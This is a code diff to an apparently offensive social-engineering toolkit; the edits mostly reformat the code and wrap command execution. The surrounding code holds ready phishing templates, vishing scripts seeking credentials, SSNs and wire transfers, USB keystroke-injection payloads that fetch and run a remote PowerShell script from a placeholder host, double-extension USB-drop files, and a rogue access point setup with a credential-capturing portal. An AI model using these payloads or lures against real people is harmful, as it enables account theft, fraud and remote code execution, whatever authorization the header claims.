@@ -10,10 +10,8 @@ For authorized security testing only.
 Requires written authorization before execution.
 """
 import subprocess
+from modules import safe_exec
 import json
-import os
-import time
-from datetime import datetime
 
 
 class SocialEngineeringAdvanced:
@@ -24,7 +22,7 @@ class SocialEngineeringAdvanced:
 
     def run_command(self, cmd, timeout=30):
         try:
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=timeout)
+            result = safe_exec.completed_pipe(cmd, timeout=timeout)
             return result.stdout + result.stderr
         except subprocess.TimeoutExpired:
             return f"[!] Command timed out after {timeout}s"
@@ -61,29 +59,23 @@ class SocialEngineeringAdvanced:
             "credential_harvest": {
                 "subject": "Action Required: Account Verification Needed",
                 "body": "Dear User,\n\nWe've detected unusual activity on your account. Please verify your credentials immediately to avoid temporary suspension.\n\nClick here to verify: [LINK]\n\nIT Security Team",
-                "type": "Credential Harvest"
-            },
+                "type": "Credential Harvest"},
             "mfa_bypass": {
                 "subject": "Your MFA Code",
                 "body": "Your verification code is: [CODE]\nThis code expires in 5 minutes.\nIf you didn't request this, ignore this message.",
-                "type": "MFA Bypass"
-            },
+                "type": "MFA Bypass"},
             "oauth_consent": {
                 "subject": "External App Access Request",
                 "body": "[SENDER] has requested access to your [SERVICE] account.\nApprove: [LINK]\nDeny: [LINK]",
-                "type": "OAuth Consent"
-            },
+                "type": "OAuth Consent"},
             "password_reset": {
                 "subject": "Password Reset Request",
                 "body": "A password reset was requested for your account.\nIf this was you, click: [LINK]\nIf not, contact IT immediately.",
-                "type": "Password Reset"
-            },
+                "type": "Password Reset"},
             "sharepoint": {
                 "subject": "[NAME] shared a document with you",
                 "body": "[SENDER] shared 'Q4_Report.xlsx' with you.\nView Document: [LINK]\nThis link expires in 24 hours.",
-                "type": "SharePoint Lure"
-            }
-        }
+                "type": "SharePoint Lure"}}
         template = templates.get(scenario, templates["credential_harvest"])
         return json.dumps(template, indent=2)
 
@@ -123,20 +115,25 @@ class SocialEngineeringAdvanced:
         scenarios = {
             "tech_support": {
                 "pretext": "Call from IT helpdesk about detected malware",
-                "goals": ["Get remote access credentials", "Install remote tool", "Get VPN details"],
-                "script": "Hello, this is IT Security. We detected malware on your machine. We need immediate access to fix it."
-            },
+                "goals": [
+                    "Get remote access credentials",
+                    "Install remote tool",
+                    "Get VPN details"],
+                "script": "Hello, this is IT Security. We detected malware on your machine. We need immediate access to fix it."},
             "executive": {
                 "pretext": "CEO needs urgent wire transfer",
-                "goals": ["Wire authorization", "Bank details", "Amount confirmation"],
-                "script": "This is urgent. I need you to process a wire transfer immediately."
-            },
+                "goals": [
+                    "Wire authorization",
+                    "Bank details",
+                    "Amount confirmation"],
+                "script": "This is urgent. I need you to process a wire transfer immediately."},
             "hr": {
                 "pretext": "HR needs to verify benefits enrollment",
-                "goals": ["SSN", "Date of birth", "Bank details"],
-                "script": "Hi, I'm from HR. We need to verify your benefits enrollment information."
-            }
-        }
+                "goals": [
+                    "SSN",
+                    "Date of birth",
+                    "Bank details"],
+                "script": "Hi, I'm from HR. We need to verify your benefits enrollment information."}}
         result = {
             "target": target_phone,
             "scenario": scenario,
@@ -301,24 +298,22 @@ class SocialEngineeringAdvanced:
             "rubber_ducky": {
                 "device": "USB Rubber Ducky",
                 "script": "DELAY 1000\nGUI r\nDELAY 500\nSTRING cmd\nENTER\nDELAY 500\nSTRING powershell -ep bypass -w hidden -c \"IEX(New-Object Net.WebClient).DownloadString('http://YOUR_IP/shell.ps1')\"\nENTER",
-                "description": "Keystroke injection payload"
-            },
+                "description": "Keystroke injection payload"},
             "badusb": {
                 "device": "Arduino-based USB",
                 "script": "Keyboard.begin();\nKeyboard.println(\"powershell -ep bypass -w hidden\");\nKeyboard.println(\"IEX(New-Object Net.WebClient).DownloadString('http://YOUR_IP/shell.ps1')\");",
-                "description": "Arduino USB attack device"
-            },
+                "description": "Arduino USB attack device"},
             "usbdrop": {
                 "device": "Standard USB Drive",
-                "contents": [" autorun.inf", " report.docx.exe", " salary_2024.xlsx.exe"],
-                "description": "Social engineering USB drop"
-            },
+                "contents": [
+                    " autorun.inf",
+                    " report.docx.exe",
+                    " salary_2024.xlsx.exe"],
+                "description": "Social engineering USB drop"},
             "hak5_wifi_pineapple": {
                 "device": "WiFi Pineapple",
                 "attack": "Evil Portal + credential capture",
-                "description": "Rogue access point"
-            }
-        }
+                "description": "Rogue access point"}}
         payload = payloads.get(payload_type, payloads["rubber_ducky"])
         return json.dumps(payload, indent=2)
 
@@ -350,16 +345,13 @@ class SocialEngineeringAdvanced:
                 "hostapd_conf": f"interface=wlan0\ndriver=nl80211\nssid={ssid}\nhw_mode=g\nchannel=6\nwpa=2\nwpa_passphrase=welcome123\nwpa_key_mgmt=WPA-PSK",
                 "dhcp_range": "192.168.1.100,192.168.1.200",
                 "gateway": "192.168.1.1",
-                "dns": "8.8.8.8"
-            },
+                "dns": "8.8.8.8"},
             "captive_portal": "Credential harvesting login page",
             "capture_options": [
                 "Captive portal with fake login",
                 "HTTPS redirect with certificate warning",
-                "Terms of service acceptance with credential capture"
-            ],
-            "status": "WiFi bait ready for authorized testing"
-        }
+                "Terms of service acceptance with credential capture"],
+            "status": "WiFi bait ready for authorized testing"}
         return json.dumps(result, indent=2)
 
     def create_free_software_bait(self, software="video_player"):
